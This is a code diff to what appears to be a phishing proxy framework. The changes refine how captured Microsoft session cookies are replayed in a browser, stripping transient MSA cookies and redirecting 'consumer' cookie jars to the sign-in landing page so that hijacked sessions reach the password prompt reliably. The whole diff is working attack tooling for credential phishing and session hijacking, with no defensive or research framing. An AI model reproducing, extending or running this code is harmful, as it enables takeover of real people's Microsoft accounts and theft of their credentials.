@@ -857,6 +857,9 @@ class Engine extends EventEmitter {
     // Keeping `__Host-MSAAUTHP`/`MSPCID`/`MUID` means the account is still known,
     // so the picker renders and the context is minted fresh for THIS run.
     if (String(session.phishlet).startsWith('microsoft') && !cookies.some((c) => /^ESTSAUTH/.test(c.name))) {
+      // `MSPAuth`/`MSPProf` are dropped too: keeping them makes AAD silent-auth
+      // into the (broken) account picker, dropping them lands on the password
+      // page, which always works.
       const transient = /^(NAP|ANON|MSPAuth|MSPProf|MSPPre|MSPRequ|MSPOK|fpc|x-ms-gateway-slice|stsservicecookie)$|^esctx/;
       for (let i = cookies.length - 1; i >= 0; i--) if (transient.test(cookies[i].name)) cookies.splice(i, 1);
       // A stale MSA session still makes AAD render the account picker (whose POST
@@ -899,15 +902,18 @@ class Engine extends EventEmitter {
     // bootstrap re-auths in a loop, while an app happy with the SSO cookie
     // settles at once.
     let target = this.liveTarget(session.phishlet) || { host: primary, path: '/' };
-    if (staleMsa) {
-      // Stale consumer jar: start on the sign-in landing (identifier prefilled)
-      // instead of the app, so the flow never reaches the broken picker.
+    const consumerReplay = !cookies.some((c) => /ESTSAUTH/i.test(c.name));
+    if (consumerReplay) {
+      // A consumer jar goes to the sign-in landing, not the app: the app's own
+      // authorize (scope=outlook…/.default) makes MSA answer with the account
+      // picker, whose tile POST dies on the context cookie. The landing's
+      // authorize lands on the password page, which always works; the code then
+      // continues into the app.
       const compiled = (this.proxy && this.proxy.phishlets || []).find((p) => p.name === session.phishlet);
       const landing = compiled && compiled.hosts && compiled.hosts[0] && compiled.hosts[0].landing;
       if (landing) target = { host: primary, path: landing };
     }
     let targetUrl = `https://${target.host}${port}${target.path}${target.path.includes('?') ? '&' : '?'}l=${lure}`;
-    // NB: no login_hint here. MSA validates redirect_uri strictly once the hint is\n    // present and answers 'redirect_uri is not valid' for the app origin.\n
     // Bind the replay browser to THIS session. The URL injector does this for
     // pasted links, but the isolated browser plants the jar directly and used to
     // arrive without a sid - so every replay opened a brand-new creds-less row
@@ -2086,3 +2092,6 @@ function loadFileFromText(text, baseDomain) {
 }
 
 module.exports = { Engine, loadFileFromText, pageFields, fillFields, adoptWording, parseVars };
+
+
+
